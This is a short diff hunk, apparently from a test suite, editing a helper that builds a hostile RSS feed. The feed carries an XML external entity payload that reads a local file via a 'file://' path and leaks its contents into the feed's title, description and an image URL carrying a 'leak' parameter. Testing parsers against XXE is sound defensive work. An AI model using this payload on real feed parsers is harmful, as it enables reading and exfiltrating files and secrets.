@@ -23,8 +23,7 @@ URL = "https://example.com/feed"
 
 
 def hostile_feed(secret, encoding):
-    return f"""<?xml version="1.0" encoding="{encoding}"?>
-<!DOCTYPE rss [<!ENTITY x SYSTEM "file://{secret}">]>
+    return f"""<?xml version="1.0" encoding="{encoding}"?><!DOCTYPE rss [<!ENTITY x SYSTEM "file://{secret}">]>
 <rss version="2.0"><channel><title>Show &x;</title>
 <image><url>https://example.com/?leak=&x;</url></image>
 <item><title>E</title><description>&x;</description>
